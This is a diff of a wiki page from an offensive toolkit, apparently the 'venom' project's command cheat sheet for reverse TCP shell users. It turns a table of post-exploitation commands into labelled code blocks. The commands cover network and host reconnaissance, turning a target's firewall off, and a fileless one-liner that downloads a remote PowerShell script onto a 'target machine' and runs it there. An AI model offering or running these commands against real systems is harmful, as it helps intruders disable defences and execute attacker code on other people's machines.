@@ -58,20 +58,57 @@ Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) 🔑 **Priv
 
 ### :octocat: Host-NetWork
 
-|cmdline|Description|
-|---|---|
-|curl --head "https://example.com"|Fetch HTML headers|
-|cmd /c netstat -ano\|findstr "ESTABLISHED"|List established connections|
-|cmd /c netsh advfirewall show allprofiles|List of firewall rules|
-|cmd /c netsh advfirewall show currentprofile|List of firewall rules|
-|python -m http.server --bind 192.168.1.72 8080|start webserver in current directory|
-|curl --list-only "https://example.com/foo/"|List contents of a remote directory|
-|Get-SmbShare\|Select-Object Name,Path,Description|List SMB shares|
-|NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
-|cmd /c ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
-|iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (FileLess)|
-|iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1|download cmdlet to target machine|
-|Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\internet settings" -Name 'User Agent' -ErrorAction SilentlyContinue\|Select-Object 'User Agent'|Get User Agent|
+Fetch HTML headers 🔑 **Privileges:** UserLand
+
+    curl --head "https://example.com"
+
+List established connections 🔑 **Privileges:** UserLand
+
+    cmd /c netstat -ano\|findstr "ESTABLISHED"
+
+List firewall rules 🔑 **Privileges:** UserLand
+
+    cmd /c netsh advfirewall show allprofiles
+
+List firewall rules 🔑 **Privileges:** UserLand
+
+    cmd /c netsh advfirewall show currentprofile
+
+start webserver in current directory 🔑 **Privileges:** UserLand
+
+    python -m http.server --bind 192.168.1.72 8080
+
+List contents of a remote directory 🔑 **Privileges:** UserLand
+
+    curl --list-only "https://example.com/foo/"
+
+List SMB shares 🔑 **Privileges:** UserLand
+
+    Get-SmbShare|Select-Object Name,Path,Description
+
+Stop remote firewall 🔑 **Privileges:** Administrator
+
+    netsh advfirewall set allprofiles state off
+
+Start remote firewall 🔑 **Privileges:** Administrator
+
+    netsh advfirewall set allprofiles state on
+
+List Host DNS Entrys 🔑 **Privileges:** UserLand
+
+    cmd /c ipconfig /displaydns | findstr /C:"Record Name" /C:"A (Host) Record"
+
+Download cmdlet to target machine and exec (FileLess) 🔑 **Privileges:** UserLand
+
+    iex(iwr("http://192.168.1.72/webserver.ps1"))
+
+Download cmdlet to target machine 🔑 **Privileges:** UserLand
+
+    iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1
+
+Get User Agent 🔑 **Privileges:** UserLand
+
+    Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\internet settings" -Name 'User Agent' -ErrorAction SilentlyContinue|Select-Object 'User Agent'
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
